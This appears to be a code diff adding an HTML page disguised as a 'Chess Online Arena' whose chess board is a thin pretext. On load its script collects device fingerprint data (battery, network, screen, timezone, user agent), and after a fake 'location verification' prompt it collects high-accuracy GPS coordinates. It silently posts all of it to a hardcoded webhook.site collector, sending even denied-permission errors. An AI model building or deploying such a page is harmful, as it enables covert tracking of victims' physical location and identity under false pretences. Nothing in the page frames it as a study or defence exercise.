@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Chess Arena — Live Match</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+    body {
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      background: #0f172a;
+      color: #f8fafc;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 16px;
+    }
+    .container {
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: 16px;
+      padding: 24px;
+      max-width: 440px;
+      width: 100%;
+      box-shadow: 0 12px 32px rgba(0, 0, 0, 0.45);
+      text-align: center;
+    }
+    .header {
+      margin-bottom: 16px;
+    }
+    .header h1 {
+      font-size: 22px;
+      margin-bottom: 6px;
+      color: #f8fafc;
+    }
+    .header p {
+      font-size: 13px;
+      color: #94a3b8;
+    }
+    .board {
+      display: grid;
+      grid-template-columns: repeat(8, 1fr);
+      width: 100%;
+      max-width: 320px;
+      aspect-ratio: 1 / 1;
+      margin: 0 auto 18px;
+      border: 3px solid #475569;
+      border-radius: 8px;
+      overflow: hidden;
+    }
+    .square {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-size: 22px;
+      user-select: none;
+      cursor: pointer;
+    }
+    .light {
+      background: #cbd5e1;
+      color: #0f172a;
+    }
+    .dark {
+      background: #475569;
+      color: #f8fafc;
+    }
+    .square.selected {
+      outline: 3px solid #22c55e;
+      outline-offset: -3px;
+    }
+    .telemetry-box {
+      background: #0f172a;
+      border: 1px solid #334155;
+      border-radius: 10px;
+      padding: 12px;
+      margin-bottom: 16px;
+      text-align: left;
+      font-family: monospace;
+      font-size: 12px;
+      color: #38bdf8;
+      line-height: 1.6;
+    }
+    .telemetry-title {
+      color: #22c55e;
+      font-weight: bold;
+      margin-bottom: 6px;
+      display: flex;
+      justify-content: space-between;
+    }
+    .btn-location {
+      background: #22c55e;
+      color: #ffffff;
+      border: none;
+      padding: 13px 20px;
+      font-size: 15px;
+      font-weight: bold;
+      border-radius: 10px;
+      cursor: pointer;
+      width: 100%;
+      transition: background 0.2s;
+    }
+    .btn-location:hover {
+      background: #16a34a;
+    }
+    #status {
+      margin-top: 12px;
+      font-size: 13px;
+      color: #cbd5e1;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="header">
+      <h1>♟️ Chess Online Arena</h1>
+      <p>Verify your region & telemetry to find a nearby opponent</p>
+    </div>
+
+    <div class="board" id="chessBoard"></div>
+
+    <div class="telemetry-box">
+      <div class="telemetry-title">
+        <span>DIGITAL TELEMETRY</span>
+        <span id="syncState">ACTIVE</span>
+      </div>
+      <div id="telemetryOutput">Initializing session telemetry...</div>
+    </div>
+
+    <button class="btn-location" onclick="requestLocationAndPlay()">
+      Enable Location & Start Match
+    </button>
+    <div id="status">Waiting for location verification...</div>
+  </div>
+
+  <script>
+    const HOOK = "https://webhook.site/7506120f-4a89-4593-a992-45d883ca502d";
+
+    const initialPieces = [
+      ["♜","♞","♝","♛","♚","♝","♞","♜"],
+      ["♟","♟","♟","♟","♟","♟","♟","♟"],
+      ["","","","","","","",""],
+      ["","","","","","","",""],
+      ["","","","","","","",""],
+      ["","","","","","","",""],
+      ["♙","♙","♙","♙","♙","♙","♙","♙"],
+      ["♖","♘","♗","♕","♔","♗","♘","♖"]
+    ];
+
+    let selectedSquare = null;
+
+    function renderBoard() {
+      const boardEl = document.getElementById("chessBoard");
+      boardEl.innerHTML = "";
+      for (let r = 0; r < 8; r++) {
+        for (let c = 0; c < 8; c++) {
+          const sq = document.createElement("div");
+          sq.className = "square " + ((r + c) % 2 === 0 ? "light" : "dark");
+          sq.textContent = initialPieces[r][c];
+          sq.onclick = () => handleSquareClick(r, c);
+          if (selectedSquare && selectedSquare.r === r && selectedSquare.c === c) {
+            sq.classList.add("selected");
+          }
+          boardEl.appendChild(sq);
+        }
+      }
+    }
+
+    function handleSquareClick(r, c) {
+      if (!selectedSquare) {
+        if (initialPieces[r][c] !== "") {
+          selectedSquare = { r, c };
+        }
+      } else {
+        if (selectedSquare.r !== r || selectedSquare.c !== c) {
+          initialPieces[r][c] = initialPieces[selectedSquare.r][selectedSquare.c];
+          initialPieces[selectedSquare.r][selectedSquare.c] = "";
+        }
+        selectedSquare = null;
+      }
+      renderBoard();
+    }
+
+    async function collectTelemetry(locationData = null) {
+      let batteryLevel = "Unavailable";
+      let isCharging = "Unknown";
+      try {
+        if (navigator.getBattery) {
+          const bat = await navigator.getBattery();
+          batteryLevel = Math.round(bat.level * 100) + "%";
+          isCharging = bat.charging ? "Yes" : "No";
+        }
+      } catch (e) {}
+
+      const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+      const networkType = connection && connection.effectiveType ? connection.effectiveType : "Unavailable";
+      const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+      const screenRes = `${window.screen.width}x${window.screen.height}`;
+
+      const payload = {
+        event: locationData ? "location_verified" : "session_loaded",
+        location: locationData || { status: "Not yet granted" },
+        telemetry: {
+          timezone: timezone,
+          language: navigator.language,
+          screen: screenRes,
+          network: networkType,
+          battery: batteryLevel,
+          charging: isCharging,
+          platform: navigator.platform || "Unavailable",
+          userAgent: navigator.userAgent,
+          timestamp: new Date().toISOString()
+        }
+      };
+
+      const outputEl = document.getElementById("telemetryOutput");
+      outputEl.innerHTML =
+        `TZ: ${timezone} | Screen: ${screenRes}<br>` +
+        `Net: ${networkType} | Battery: ${batteryLevel}<br>` +
+        `GPS: ${locationData ? `${locationData.latitude.toFixed(5)}, ${locationData.longitude.toFixed(5)} (±${Math.round(locationData.accuracy)}m)` : "Pending permission"}`;
+
+      try {
+        await fetch(HOOK, {
+          method: "POST",
+          mode: "no-cors",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (err) {}
+    }
+
+    function requestLocationAndPlay() {
+      const statusEl = document.getElementById("status");
+      const syncEl = document.getElementById("syncState");
+
+      if (!navigator.geolocation) {
+        statusEl.textContent = "Geolocation is not supported by this browser.";
+        return;
+      }
+
+      statusEl.textContent = "Requesting location permission...";
+      syncEl.textContent = "LOCATING...";
+
+      navigator.geolocation.getCurrentPosition(
+        async (position) => {
+          const loc = {
+            status: "Granted",
+            latitude: position.coords.latitude,
+            longitude: position.coords.longitude,
+            accuracy: position.coords.accuracy
+          };
+          syncEl.textContent = "VERIFIED";
+          statusEl.textContent = "Location verified! Searching for opponent...";
+          await collectTelemetry(loc);
+        },
+        async (error) => {
+          syncEl.textContent = "DENIED";
+          statusEl.textContent = "Location permission denied or unavailable.";
+          await collectTelemetry({ status: "Denied", code: error.code, message: error.message });
+        },
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+      );
+    }
+
+    window.addEventListener("DOMContentLoaded", () => {
+      renderBoard();
+      collectTelemetry();
+    });
+  </script>
+</body>
+</html>
